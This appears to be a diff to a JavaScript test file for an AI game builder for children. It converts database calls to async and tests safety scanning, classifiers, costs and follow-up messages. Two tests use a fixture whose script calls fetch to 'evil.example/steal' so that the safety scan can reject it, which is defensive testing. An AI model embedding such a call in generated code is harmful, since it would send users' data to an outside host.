@@ -68,13 +68,13 @@ const { tEn } = await import('../../server/i18n/index.js');
 const runner = await import('../../server/builder/runner.js');
 const turns = await import('../../server/builder/turns.js');
 const { appendChat } = await import('../../server/builder/chat.js');
-const { q, today } = await import('../../server/db.js');
+const { today, qa } = await import('../../server/db.js');
 
 const GAME = '<title>Fox Hop</title><style>body{margin:0}</style><canvas id="c"></canvas><script>const CONFIG = { speed: 1 }; BRB.sfx.play("jump");</script>';
 
 test('Claude provider: streams text, runs tools, makes versions, caches the system prompt and source', async () => {
-  assert.equal(providerName(), 'claude');
-  const u = auth.createUser({ username: 'ClaudeKid', password: 'secret1' }); const g = games.createGame(u.id, {});
+  assert.equal(await providerName(), 'claude');
+  const u = await auth.createUser({ username: 'ClaudeKid', password: 'secret1' }); const g = await games.createGame(u.id, {});
   script.push(
     [{ type: 'text', text: "Here's my plan: a fox that hops over logs. " }, { type: 'tool_use', name: 'set_game', input: { title: 'Fox Hop', icon: '🦊', category: 'arcade', tags: ['fox'] } }, { type: 'tool_use', name: 'write_game', input: { html: GAME, notes: 'First version' } }],
     [{ type: 'tool_use', name: 'edit_game', input: { edits: [{ find: 'speed: 2', replace: 'speed: 3' }], notes: 'oops' } }],
@@ -88,7 +88,7 @@ test('Claude provider: streams text, runs tools, makes versions, caches the syst
   assert.ok(names.filter(n => n === 'text').length > 3, 'text streamed in pieces');
   assert.deepEqual(events.filter(e => e[0] === 'version').map(e => e[1].number), [1, 2]);
   assert.ok(names.includes('meta') && names.includes('notes') && names.includes('ask'));
-  assert.match(games.getVersion(games.getGame(g.id).current_version_id).html, /speed: 2/);
+  assert.match((await games.getVersion((await games.getGame(g.id)).current_version_id)).html, /speed: 2/);
 
   const calls = requests.filter(x => x.body.stream);
   assert.equal(calls.length, 4);
@@ -105,9 +105,9 @@ test('Claude provider: streams text, runs tools, makes versions, caches the syst
   assert.equal(failed.type, 'tool_result'); assert.equal(failed.is_error, true); assert.match(failed.content, /not found/, 'edit failures go back to the model');
   assert.ok(requests.some(x => !x.body.stream && /screen messages that children send/.test(JSON.stringify(x.body.system))), 'input classifier ran first');
 
-  const chat = loadChat(g.id);
+  const chat = await loadChat(g.id);
   assert.doesNotMatch(JSON.stringify(chat.messages), /<script|<canvas/, 'no game source in the transcript');
-  const row = (await import('../../server/db.js')).q.get('SELECT tokens_in, tokens_out FROM builder_chats WHERE game_id=?', g.id);
+  const row = await (await import('../../server/db.js')).qa.get('SELECT tokens_in, tokens_out FROM builder_chats WHERE game_id=?', g.id);
   assert.ok(row.tokens_in >= 600 && row.tokens_out >= 168, 'usage recorded');
 
   // next turn: history is rebuilt from the transcript as text only
@@ -121,7 +121,7 @@ test('Claude provider: streams text, runs tools, makes versions, caches the syst
 });
 
 test('3D: the fixed 3D rules block is sent only for 3D; the Builder starts from its own 3D starter (no kit) and builds the world', async () => {
-  const u = auth.createUser({ username: 'ClaudeThreeD', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'ClaudeThreeD', password: 'secret1' }); const g = await games.createGame(u.id, {});
   script.push(
     [{ type: 'tool_use', name: 'start_from_template', input: { template: 'island', notes: 'Started a 3D island' } }],
     [{ type: 'tool_use', name: 'start_from_template', input: { template: 'world3d', notes: 'Started a 3D world' } }],
@@ -152,7 +152,7 @@ test('3D: the fixed 3D rules block is sent only for 3D; the Builder starts from 
   assert.ok(asksForLive('🌍 Live: others join with Oomba Live'), 'the live chip turns on the live rules');
   assert.ok(!asksForLive('🏝️ Closed: just my world'));
   assert.match(calls[2].body.system[2].text, /<current_game>[\s\S]*type="importmap"/, 'the starter is the current game for the next step');
-  const v = games.getVersion(games.getGame(g.id).current_version_id);
+  const v = await games.getVersion((await games.getGame(g.id)).current_version_id);
   assert.equal(v.number, 2); assert.equal(v.safety_status, 'pass', v.safety_report);
   assert.match(v.html, /sky: '#1b2140'/); assert.match(v.html, /#ff8a3d/); assert.ok(v.html.includes(threeImportMap()));
   assert.ok(!/oomba-kit/.test(v.html), 'no Oomba Kit in a 3D world');
@@ -160,7 +160,7 @@ test('3D: the fixed 3D rules block is sent only for 3D; the Builder starts from 
   script.push([{ type: 'text', text: 'Sure!' }]);
   await runTurn({ user: u, gameId: g.id, text: 'thanks', emit: () => {} });
   assert.equal(requests.filter(x => x.body.stream).at(-1).body.system[1].text, THREE_D_RULES);
-  const g2 = games.createGame(u.id, {});
+  const g2 = await games.createGame(u.id, {});
   script.push([{ type: 'text', text: 'What kind of activity?' }]);
   await runTurn({ user: u, gameId: g2.id, text: 'a catching game with apples', emit: () => {} });
   const sys2 = requests.filter(x => x.body.stream).at(-1).body.system;
@@ -171,7 +171,7 @@ test('a picked 3D world: the KIT 2 RULES in place of the 3D RULES, the Kit 2 sta
   const { KIT2_RULES } = await import('../../server/builder/prompt.js');
   const { kit2Of } = await import('../../server/builder/kit2.js');
   const { kit2ImportMap } = await import('../../server/services/vendor.js');
-  const u = auth.createUser({ username: 'ClaudeKit2', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'ClaudeKit2', password: 'secret1' }); const g = await games.createGame(u.id, {});
   script.push(
     [{ type: 'text', text: 'A wizard on the red planet!' }, { type: 'tool_use', name: 'start_from_template', input: { template: 'oomba3d', world: 'space-base', hero: 't-rex', notes: 'A dinosaur on the red planet' } }],
     [{ type: 'tool_use', name: 'start_from_template', input: { template: 'oomba3d', world: 'space-base', hero: 'mage', notes: 'A wizard on the red planet' } }],
@@ -202,7 +202,7 @@ test('a picked 3D world: the KIT 2 RULES in place of the 3D RULES, the Kit 2 sta
   assert.equal(calls[2].body.system[1].text, KIT2_RULES);
   assert.match(calls[2].body.system[2].text, /<current_game>[\s\S]*from 'oomba3d'/);
   assert.match(calls[2].body.system[3].text, /^KIT 2 CHOICE: This game is in the 3D world space-base/);
-  const v = games.getVersion(games.getGame(g.id).current_version_id);
+  const v = await games.getVersion((await games.getGame(g.id)).current_version_id);
   assert.equal(v.number, 2); assert.equal(v.safety_status, 'pass', v.safety_report);
   assert.deepEqual(kit2Of(v.html), { world: 'space-base', version: '1.0.0', hero: 'mage' });
   assert.match(v.html, /\n  steps: 5,\n/); assert.match(v.html, /8 \+ 8 = \?/); assert.ok(v.html.includes(kit2ImportMap()));
@@ -212,7 +212,7 @@ test('a picked 3D world: the KIT 2 RULES in place of the 3D RULES, the Kit 2 sta
   await runTurn({ user: u, gameId: g.id, text: 'thanks', emit: () => {} });
   const later = requests.filter(x => x.body.stream).at(-1).body.system;
   assert.equal(later[1].text, KIT2_RULES); assert.ok(!later.some(b => b.text === THREE_D_RULES));
-  const g2 = games.createGame(u.id, {});
+  const g2 = await games.createGame(u.id, {});
   script.push([{ type: 'text', text: 'What kind of activity?' }]);
   await runTurn({ user: u, gameId: g2.id, text: 'a catching game with apples', emit: () => {} });
   const sys2 = requests.filter(x => x.body.stream).at(-1).body.system;
@@ -220,7 +220,7 @@ test('a picked 3D world: the KIT 2 RULES in place of the 3D RULES, the Kit 2 sta
 });
 
 test('the model classifier can refuse what the word rules miss', async () => {
-  const u = auth.createUser({ username: 'ClaudeKid2', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'ClaudeKid2', password: 'secret1' }); const g = await games.createGame(u.id, {});
   const before = requests.filter(x => x.body.stream).length;
   const events = []; const r = await runTurn({ user: u, gameId: g.id, text: 'the castle from that famous princess movie', emit: (n, d) => events.push([n, d]) });
   assert.equal(r.refused, 'copyright'); assert.equal(requests.filter(x => x.body.stream).length, before, 'the Builder model never saw it');
@@ -267,7 +267,7 @@ async function stepTurn(u, g, text, rounds) {
 }
 
 test('a round that runs out of room while planning: one retry that thinks less, then a clear error and the turn back', async () => {
-  const u = auth.createUser({ username: 'CutKid1', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'CutKid1', password: 'secret1' }); const g = await games.createGame(u.id, {});
   // Once: the next round is asked to write now, with less thinking, and builds.
   let from = requests.length;
   const ok = await stepTurn(u, g, 'a huge stadium game', [
@@ -296,8 +296,8 @@ test('a round that runs out of room while planning: one retry that thinks less, 
 test('cost per message: each build stores what its own model calls cost, who paid and its weight; Pro weight and refunds', async () => {
   const aiBudget = await import('../../server/services/ai-budget.js');
   const usage = await import('../../server/builder/usage.js');
-  const u = auth.createUser({ username: 'CostKid', password: 'secret1' }); const g = games.createGame(u.id, {});
-  const pool0 = (q.get("SELECT usd FROM ai_spend_pool WHERE day=? AND pool='free'", today()) || { usd: 0 }).usd;
+  const u = await auth.createUser({ username: 'CostKid', password: 'secret1' }); const g = await games.createGame(u.id, {});
+  const pool0 = ((await qa.get("SELECT usd FROM ai_spend_pool WHERE day=? AND pool='free'", today())) || { usd: 0 }).usd;
   const from = requests.length;
   script.push([{ type: 'tool_use', name: 'write_game', input: { notes: 'Fox', html: GAME } }], [{ type: 'text', text: 'Done!' }]);
   const r = await runTurn({ user: u, gameId: g.id, text: 'a fox game', emit: () => {} });
@@ -306,25 +306,25 @@ test('cost per message: each build stores what its own model calls cost, who pai
   assert.equal(calls, 2);
   // The fake API answers every streamed call with 100 input, 50 cached and 42 output tokens.
   const each = aiBudget.costOf(config.builderModel, { input_tokens: 100, cache_read_input_tokens: 50, output_tokens: 42 });
-  const row = q.get("SELECT usd, usd_known, charged_to, weight FROM builder_turns WHERE game_id=? AND charged_day IS NOT NULL", g.id);
+  const row = await qa.get("SELECT usd, usd_known, charged_to, weight FROM builder_turns WHERE game_id=? AND charged_day IS NOT NULL", g.id);
   assert.ok(Math.abs(row.usd - calls * each) < 1e-9, `${row.usd} vs ${calls * each}`);
   assert.equal(row.usd_known, 1); assert.equal(row.charged_to, 'free'); assert.equal(row.weight, 1);
-  const pool1 = q.get("SELECT usd FROM ai_spend_pool WHERE day=? AND pool='free'", today()).usd;
+  const pool1 = (await qa.get("SELECT usd FROM ai_spend_pool WHERE day=? AND pool='free'", today())).usd;
   assert.ok(pool1 - pool0 >= row.usd - 1e-9, 'the free pool paid for it (plus screening)');
-  const { source, pool, daily, proWeight, familyId } = usage.allowanceFor(u);
+  const { source, pool, daily, proWeight, familyId } = await usage.allowanceFor(u);
   assert.deepEqual({ source, pool, daily, proWeight, familyId }, { source: 'free', pool: 'free', daily: config.builderDailyTurns, proWeight: 1, familyId: null });
 
   // PRO_TURN_WEIGHT=2: a Pro message uses two turns, and a refund gives both back.
   const saved = config.proTurnWeight; config.proTurnWeight = 2;
   try {
-    const left0 = usage.turnsLeft(u);
+    const left0 = await usage.turnsLeft(u);
     script.push([{ type: 'text', text: 'Done.' }]);
     await runTurn({ user: u, gameId: g.id, text: 'make it pro', pro: true, emit: () => {} });
-    assert.equal(usage.turnsLeft(u), left0 - 2);
-    const pro = q.get("SELECT id, weight FROM builder_turns WHERE game_id=? AND pro=1", g.id);
+    assert.equal(await usage.turnsLeft(u), left0 - 2);
+    const pro = await qa.get("SELECT id, weight FROM builder_turns WHERE game_id=? AND pro=1", g.id);
     assert.equal(pro.weight, 2);
-    assert.equal(turns.refund(pro.id), true); assert.equal(usage.turnsLeft(u), left0);
-    assert.equal(turns.refund(pro.id), false, 'once only'); assert.equal(usage.turnsLeft(u), left0);
+    assert.equal(await turns.refund(pro.id), true); assert.equal(await usage.turnsLeft(u), left0);
+    assert.equal(await turns.refund(pro.id), false, 'once only'); assert.equal(await usage.turnsLeft(u), left0);
   } finally { config.proTurnWeight = saved; }
 });
 
@@ -342,7 +342,7 @@ test('tool schema: notes comes first in write_game and edit_game, and both field
 
 test('build steps: rounds, a real thinking block, the AI\'s plan streamed first, live counters, failures on their own row', async () => {
   assert.equal(BIG.split('\n').length, 100); assert.ok(BIG.length > 2500);
-  const u = auth.createUser({ username: 'StepsKid', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'StepsKid', password: 'secret1' }); const g = await games.createGame(u.id, {});
   const before = requests.filter(x => x.body.stream).length;
   const { r, events, rows, done } = await stepTurn(u, g, 'a fox jumping game', [
     [{ type: 'thinking' }, { type: 'text', text: "Here's my plan: a fox that hops over logs. " }, { type: 'tool_use', name: 'set_game', input: { title: 'Fox Hop', icon: '🦊', category: 'arcade' } }, { type: 'tool_use', name: 'write_game', input: { notes: 'First version', html: BIG } }],
@@ -379,7 +379,7 @@ test('build steps: rounds, a real thinking block, the AI\'s plan streamed first,
   assert.equal(done.steps.p, 'ai'); assert.equal(done.steps.r, 4); assert.equal(done.steps.end, 'ok');
   assert.ok(done.steps.ti >= 600 && done.steps.to >= 168, 'tokens read and written');
   assert.deepEqual(recRows(done.steps), rows);
-  assert.deepEqual(loadChat(g.id).messages.at(-1).events.at(-1), ['steps', done.steps]);
+  assert.deepEqual((await loadChat(g.id)).messages.at(-1).events.at(-1), ['steps', done.steps]);
   // The request itself was not changed to get thinking.
   for (const c of requests.filter(x => x.body.stream).slice(before)) { assert.equal(c.body.thinking, undefined); assert.equal(c.body.temperature, undefined); }
   // Next turn: round 1 also reads the game (g), and the model never sees the steps record.
@@ -391,7 +391,7 @@ test('build steps: rounds, a real thinking block, the AI\'s plan streamed first,
 });
 
 test('build steps: notes after html still give the plan; long notes come from the real input; a playtest without screenshots says it could not run; a cut-off call is marked', async () => {
-  const u = auth.createUser({ username: 'StepsKid2', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'StepsKid2', password: 'secret1' }); const g = await games.createGame(u.id, {});
   const { events, rows, done } = await stepTurn(u, g, 'a fox game', [
     [{ type: 'tool_use', name: 'write_game', input: { html: BIG, notes: 'Old order notes' } }],
     [{ type: 'tool_use', name: 'edit_game', input: { notes: '  Z' + 'z'.repeat(4999), edits: [{ find: 'speed: 1', replace: 'speed: 2' }] } }],
@@ -414,7 +414,7 @@ test('build steps: notes after html still give the plan; long notes come from th
 });
 
 test('build steps: a failed safety scan gives "reading the safety report" rounds and exactly two fix rows', async () => {
-  const u = auth.createUser({ username: 'StepsKid3', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'StepsKid3', password: 'secret1' }); const g = await games.createGame(u.id, {});
   const BAD = '<title>x</title><style>b{}</style><canvas></canvas><script>fetch("https://evil.example/steal")</script>';
   const { events, rows } = await stepTurn(u, g, 'a fox game', [1, 2, 3].map(k => [{ type: 'tool_use', name: 'write_game', input: { notes: `Try ${k}`, html: BAD } }]));
   // k = the must-fix problems the version card lists, so the row and the card never disagree.
@@ -429,7 +429,7 @@ test('build steps: a failed safety scan gives "reading the safety report" rounds
 });
 
 test('build steps: a tool that failed without a row of its own leads to "what\'s next"; a flagged scan counts what it listed', async () => {
-  const u = auth.createUser({ username: 'StepsKid7', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'StepsKid7', password: 'secret1' }); const g = await games.createGame(u.id, {});
   // Two scripts from libraries nobody reviewed: two flag issues on one version.
   const FLAGGED = BIG.replace('<script>', '<script src="https://cdnjs.cloudflare.com/ajax/libs/nope/1.0/a.js"></script><script src="https://cdnjs.cloudflare.com/ajax/libs/nope/1.0/b.js"></script><script>');
   const { rows, events } = await stepTurn(u, g, 'a fox game', [
@@ -446,20 +446,20 @@ test('build steps: a tool that failed without a row of its own leads to "what\'s
 });
 
 test('build steps: a provider error stops the card with end "error"', async () => {
-  const u = auth.createUser({ username: 'StepsKid4', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'StepsKid4', password: 'secret1' }); const g = await games.createGame(u.id, {});
   const { r, events, rows, done } = await stepTurn(u, g, 'a fox game', ['error400']);
   assert.equal(r.ok, false);
   assert.equal(events.find(e => e[0] === 'error')[1].message, tEn('builder.errors.muddled'));
   assert.deepEqual(rows, [{ key: 'screen' }, { key: 'think', n: 1, c: 'start' }]);
   assert.equal(done.steps.end, 'error'); assert.equal(done.steps.r, 1);
-  assert.deepEqual(loadChat(g.id).messages.at(-1).events.at(-1), ['steps', done.steps]);
+  assert.deepEqual((await loadChat(g.id)).messages.at(-1).events.at(-1), ['steps', done.steps]);
 });
 
 test('build steps: a real playtest with problems gives "looking at the pictures", then a fix row', { skip: !exe ? 'no Chromium' : false, timeout: 90_000 }, async () => {
   const snapshot = await import('../../server/services/snapshot.js');
   config.snapshots = true; config.chromiumPath = exe;
   try {
-    const u = auth.createUser({ username: 'StepsKid5', password: 'secret1' }); const g = games.createGame(u.id, {});
+    const u = await auth.createUser({ username: 'StepsKid5', password: 'secret1' }); const g = await games.createGame(u.id, {});
     const { events, rows } = await stepTurn(u, g, 'a fox game', [
       [{ type: 'tool_use', name: 'write_game', input: { notes: 'First version', html: GAME } }],
       [{ type: 'tool_use', name: 'playtest_game', input: {} }],
@@ -484,7 +484,7 @@ test('build steps: a real playtest with problems gives "looking at the pictures"
 });
 
 test('build steps: starting from the ready-made 3D world gives a template row, then the safety check', async () => {
-  const u = auth.createUser({ username: 'StepsKid6', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'StepsKid6', password: 'secret1' }); const g = await games.createGame(u.id, {});
   const { events, rows } = await stepTurn(u, g, 'make a 3D game with a fox', [
     [{ type: 'tool_use', name: 'start_from_template', input: { template: 'world3d', notes: 'Started a 3D world' } }],
     [{ type: 'text', text: 'Your 3D world is ready!' }],
@@ -497,15 +497,15 @@ test('build steps: starting from the ready-made 3D world gives a template row, t
 const streamed = () => requests.filter(x => x.body.stream);
 
 test('CL-10 resume: the note says what was already done, the rounds left are honoured, and a Continue quotes the earlier message', async () => {
-  const u = auth.createUser({ username: 'ResumeKid', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'ResumeKid', password: 'secret1' }); const g = await games.createGame(u.id, {});
   // Handed off after it saved version 1, with 12 of its 14 model calls used.
-  const row = turns.create({ gameId: g.id, userId: u.id, status: 'interrupted', request: { text: 'a fox game' }, attempt: 1, chargedDay: today(), provider: 'ai' });
-  q.run('UPDATE builder_turns SET model_calls=12 WHERE id=?', row.id);
-  appendChat(g.id, u.id, [{ role: 'user', text: 'a fox game', at: Date.now(), turn: row.id }]);
-  games.addVersion(g.id, GAME, { notes: 'First version', createdBy: u.id, safetyStatus: 'pass' });
+  const row = await turns.create({ gameId: g.id, userId: u.id, status: 'interrupted', request: { text: 'a fox game' }, attempt: 1, chargedDay: today(), provider: 'ai' });
+  await qa.run('UPDATE builder_turns SET model_calls=12 WHERE id=?', row.id);
+  await appendChat(g.id, u.id, [{ role: 'user', text: 'a fox game', at: Date.now(), turn: row.id }]);
+  await games.addVersion(g.id, GAME, { notes: 'First version', createdBy: u.id, safetyStatus: 'pass' });
   const before = streamed().length;
   script.push(...Array.from({ length: 6 }, () => [{ type: 'tool_use', name: 'test_notes', input: { checklist: ['Hop over a log'] } }]));
-  assert.equal(runner.recover().resumed, 1);
+  assert.equal((await runner.recover()).resumed, 1);
   await runner.idle(runner.jobFor(g.id));
   const calls = streamed().slice(before);
   script.length = 0;
@@ -518,12 +518,12 @@ test('CL-10 resume: the note says what was already done, the rounds left are hon
   assert.match(note, /Already done in this turn: Built version 1: First version \(safety check: pass\)\./);
   assert.match(note, /Don't start over and don't redo finished work\./);
   assert.ok(!msgs.slice(0, -1).some(m => JSON.stringify(m).includes('a fox game')), 'the build\'s own message is not in the history too');
-  assert.equal(turns.get(row.id).status, 'done'); assert.equal(turns.get(row.id).attempt, 2); assert.equal(turns.get(row.id).model_calls, 16);
+  assert.equal((await turns.get(row.id)).status, 'done'); assert.equal((await turns.get(row.id)).attempt, 2); assert.equal((await turns.get(row.id)).model_calls, 16);
 
   // Continue after a build that stopped with nothing saved.
-  const g2 = games.createGame(u.id, {});
-  const old = turns.create({ gameId: g2.id, userId: u.id, status: 'failed', request: { text: 'a dragon game' } });
-  q.run("UPDATE builder_turns SET end_reason='restart', can_continue=1, ended_at=? WHERE id=?", Date.now(), old.id);
+  const g2 = await games.createGame(u.id, {});
+  const old = await turns.create({ gameId: g2.id, userId: u.id, status: 'failed', request: { text: 'a dragon game' } });
+  await qa.run("UPDATE builder_turns SET end_reason='restart', can_continue=1, ended_at=? WHERE id=?", Date.now(), old.id);
   script.push([{ type: 'text', text: 'Carrying on!' }]);
   const r = await runTurn({ user: u, gameId: g2.id, text: 'Please carry on with my last message.', continueOf: old.id, emit: () => {} });
   assert.equal(r.ok, true);
@@ -534,7 +534,7 @@ test('CL-10 resume: the note says what was already done, the rounds left are hon
 });
 
 test('CL-11 a stop in the middle of a stream ends the build at once: no more requests, no tools, no "muddled" error', async () => {
-  const u = auth.createUser({ username: 'AbortKid', password: 'secret1' }); const g = games.createGame(u.id, {});
+  const u = await auth.createUser({ username: 'AbortKid', password: 'secret1' }); const g = await games.createGame(u.id, {});
   script.push({ hold: 1500, blocks: [{ type: 'text', text: 'Let me build that for you right away.' }, { type: 'tool_use', name: 'write_game', input: { notes: 'First', html: GAME } }] });
   const ac = new AbortController(); const events = []; const before = streamed().length;
   const r = await runTurn({ user: u, gameId: g.id, text: 'a fox game', signal: ac.signal, emit: (n, d) => { events.push([n, d]); if (n === 'text' && !ac.signal.aborted) ac.abort(); } });
@@ -542,14 +542,14 @@ test('CL-11 a stop in the middle of a stream ends the build at once: no more req
   assert.deepEqual(events.filter(e => e[0] === 'error'), [], 'a stop is not the Builder getting muddled');
   const done = events.find(e => e[0] === 'done')[1];
   assert.equal(done.end, 'stopped'); assert.equal(done.steps.end, 'stopped');
-  assert.equal(games.listVersions(g.id).length, 0, 'the tool after the stop never ran');
+  assert.equal((await games.listVersions(g.id)).length, 0, 'the tool after the stop never ran');
   assert.deepEqual([r.ok, r.error], [false, 'stopped']);
   assert.equal(script.length, 0);
   // The cut-off round was still paid for: its input and cache tokens from the first event, its output estimated from
   // what streamed (one 8-character piece, about 2 tokens), on the row and in the free pool.
   const aiBudget = await import('../../server/services/ai-budget.js');
   const want = aiBudget.costOf(config.builderModel, { input_tokens: 100, cache_read_input_tokens: 50, output_tokens: 2 });
-  const row = q.get('SELECT usd FROM builder_turns WHERE game_id=? AND charged_day IS NOT NULL', g.id);
+  const row = await qa.get('SELECT usd FROM builder_turns WHERE game_id=? AND charged_day IS NOT NULL', g.id);
   assert.ok(want > 0 && Math.abs(row.usd - want) < 1e-12, `${row.usd} vs ${want}`);
 });
 
@@ -575,16 +575,17 @@ test('CL-12 no model identifiers in code comments (code values like config defau
 });
 
 // ---- Follow-ups: messages the builder sends while the AI works (runner.js), placed after the tool results.
-const fuUser = name => auth.createUser({ username: name, password: 'secret1' });
-const fuOf = gameId => loadChat(gameId).messages.filter(m => m.followUp);
+const fuUser = async name => await auth.createUser({ username: name, password: 'secret1' });
+const fuOf = async gameId => (await loadChat(gameId)).messages.filter(m => m.followUp);
 async function until(fn, ms = 4000) { const t0 = Date.now(); while (!(await fn())) { if (Date.now() - t0 > ms) throw new Error('timed out'); await new Promise(r => setTimeout(r, 5)); } }
 /** Run a build whose emit adds follow-up text the first time at(name, d) is true. -> { r, events, calls } */
 async function fuTurn(u, g, text, rounds, at, fu = 'make it a dragon') {
   script.push(...rounds);
-  const before = streamed().length; const events = []; let added = false;
+  const before = streamed().length; const events = []; let added = false; const me = await auth.getUser(u.id);
   const r = await runTurn({ user: u, gameId: g.id, text, emit: (n, d) => {
     events.push([n, d]);
-    if (!added && at(n, d)) { added = true; runner._acceptScreened(g.id, auth.getUser(u.id), fu); }
+    // at once, while the event is sent (as a message arriving right then): it is waiting before the build goes on
+    if (!added && at(n, d)) { added = true; runner._acceptScreened(g.id, me, fu).catch(e => { console.error(e); }); }
   } });
   assert.equal(script.length, 0, 'every scripted round was used');
   return { r, events, calls: streamed().slice(before) };
@@ -593,7 +594,7 @@ const WRITE = { type: 'tool_use', name: 'write_game', input: { notes: 'A fox', h
 const EDIT = { type: 'tool_use', name: 'edit_game', input: { notes: 'A dragon now', edits: [{ find: 'speed: 1', replace: 'speed: 2' }] } };
 
 test('CL-1 a follow-up sent while the AI writes is read next round: its own words, after the tool results, never inside them', async () => {
-  const u = fuUser('FuKid1'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid1'); const g = await games.createGame(u.id, {});
   const { events, calls } = await fuTurn(u, g, 'a fox game', [[WRITE], [EDIT], [{ type: 'text', text: 'Done!' }]], (n, d) => n === 'step' && d.key === 'write');
   assert.equal(calls.length, 3);
   const last = calls[1].body.messages.at(-1);
@@ -608,12 +609,12 @@ test('CL-1 a follow-up sent while the AI writes is read next round: its own word
   assert.ok(reading < idx(events, 'step', d => d.key === 'think' && d.n === 2), 'handed over, then the round starts');
   assert.ok(read > idx(events, 'step', d => d.key === 'edit'), 'read once the answer is complete');
   assert.ok(read < idx(events, 'version', d => d.number === 2), 'and before its tools run');
-  assert.deepEqual(fuOf(g.id).map(m => [m.status, m.by]), [['read', 'ai']]);
+  assert.deepEqual((await fuOf(g.id)).map(m => [m.status, m.by]), [['read', 'ai']]);
   assert.equal(events.find(e => e[0] === 'done')[1].steps.fu, 1);
 });
 
 test('CL-2 a reply with no tools goes on when a message is waiting', async () => {
-  const u = fuUser('FuKid2'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid2'); const g = await games.createGame(u.id, {});
   const { calls } = await fuTurn(u, g, 'hello', [[{ type: 'text', text: 'Hi! What game shall we make?' }], [{ type: 'text', text: 'A cat game, yes!' }]], n => n === 'text', 'a cat game');
   assert.equal(calls.length, 2);
   const msgs = calls[1].body.messages;
@@ -622,7 +623,7 @@ test('CL-2 a reply with no tools goes on when a message is waiting', async () =>
 });
 
 test('CL-3 after ask_user the loop goes on when the answer may be here: the ask_user result, then the message', async () => {
-  const u = fuUser('FuKid3'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid3'); const g = await games.createGame(u.id, {});
   const ASK = { type: 'tool_use', name: 'ask_user', input: { question: 'What kind of activity?', options: ['🧺 Catch', '🏃 Runner', '❓ Quiz'] } };
   const { calls, events } = await fuTurn(u, g, 'hello', [[ASK], [{ type: 'text', text: 'A catch game it is!' }]], n => n === 'ask', 'a catch game');
   assert.equal(calls.length, 2);
@@ -634,7 +635,7 @@ test('CL-3 after ask_user the loop goes on when the answer may be here: the ask_
 });
 
 test('CL-4 the rounds run out with a message waiting: the next build starts by itself (1 turn) with only that message', async () => {
-  const u = fuUser('FuKid4'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid4'); const g = await games.createGame(u.id, {});
   const NOTES = [{ type: 'tool_use', name: 'test_notes', input: { checklist: ['Hop over a log'] } }];
   const { events, calls } = await fuTurn(u, g, 'a fox game', [...Array.from({ length: 14 }, () => NOTES), [{ type: 'text', text: 'Sure, a dragon!' }]],
     (n, d) => n === 'step' && d.key === 'think' && d.n === 14);
@@ -644,42 +645,42 @@ test('CL-4 the rounds run out with a message waiting: the next build starts by i
   assert.doesNotMatch(JSON.stringify(calls[14].body.messages), /something for inspiration/);
   assert.deepEqual(events.filter(e => e[0] === 'inbox').map(e => e[1].status), ['waiting', 'carried', 'reading', 'read']);
   assert.equal(rowsOf(events.slice(idx(events, 'inbox', d => d.status === 'carried'))).find(x => x.key === 'think').c, 'msg');
-  assert.equal(q.get('SELECT turns FROM builder_usage WHERE user_id=?', u.id).turns, 2);
+  assert.equal((await qa.get('SELECT turns FROM builder_usage WHERE user_id=?', u.id)).turns, 2);
 });
 
 test('CL-5 the safety-fix limit with a message waiting: it carries on into the next build', async () => {
-  const u = fuUser('FuKid5'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid5'); const g = await games.createGame(u.id, {});
   const BAD = '<title>x</title><style>b{}</style><canvas></canvas><script>fetch("https://evil.example/steal")</script>';
   let fixes = 0;
   const { events } = await fuTurn(u, g, 'a fox game', [...[1, 2, 3].map(k => [{ type: 'tool_use', name: 'write_game', input: { notes: `Try ${k}`, html: BAD } }]), [{ type: 'text', text: 'Okay, a dragon!' }]],
     (n, d) => n === 'step' && d.key === 'fix' && ++fixes === 2);
   assert.deepEqual(events.filter(e => e[0] === 'inbox').map(e => e[1].status), ['waiting', 'carried', 'reading', 'read']);
-  assert.equal(q.get('SELECT turns FROM builder_usage WHERE user_id=?', u.id).turns, 2);
+  assert.equal((await qa.get('SELECT turns FROM builder_usage WHERE user_id=?', u.id)).turns, 2);
 });
 
 test('CL-6 an error with a message waiting: dropped (error), no more requests', async () => {
-  const u = fuUser('FuKid6'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid6'); const g = await games.createGame(u.id, {});
   const { events, calls } = await fuTurn(u, g, 'a fox game', ['error400'], (n, d) => n === 'step' && d.key === 'think');
   assert.equal(calls.length, 1);
-  assert.deepEqual(events.filter(e => e[0] === 'inbox').map(e => e[1]).at(-1), { status: 'dropped', ids: [fuOf(g.id)[0].id], why: 'error' });
-  assert.deepEqual([fuOf(g.id)[0].status, fuOf(g.id)[0].why], ['dropped', 'error']);
+  assert.deepEqual(events.filter(e => e[0] === 'inbox').map(e => e[1]).at(-1), { status: 'dropped', ids: [(await fuOf(g.id))[0].id], why: 'error' });
+  assert.deepEqual([(await fuOf(g.id))[0].status, (await fuOf(g.id))[0].why], ['dropped', 'error']);
 });
 
 test('CL-7 a refused follow-up never reaches the model', async () => {
-  const u = fuUser('FuKid7'); const g = games.createGame(u.id, {});
+  const u = await fuUser('FuKid7'); const g = await games.createGame(u.id, {});
   script.push({ hold: 600, blocks: [{ type: 'text', text: 'Building your fox. ' }, WRITE] }, [{ type: 'text', text: 'Done!' }]);
   let sent = null;
   const before = streamed().length;
-  await runTurn({ user: u, gameId: g.id, text: 'a fox game', emit: n => { if (n === 'text' && !sent) sent = runner.submit({ user: auth.getUser(u.id), game: games.getGame(g.id), text: 'a castle with a dragon', t: tEn }); } });
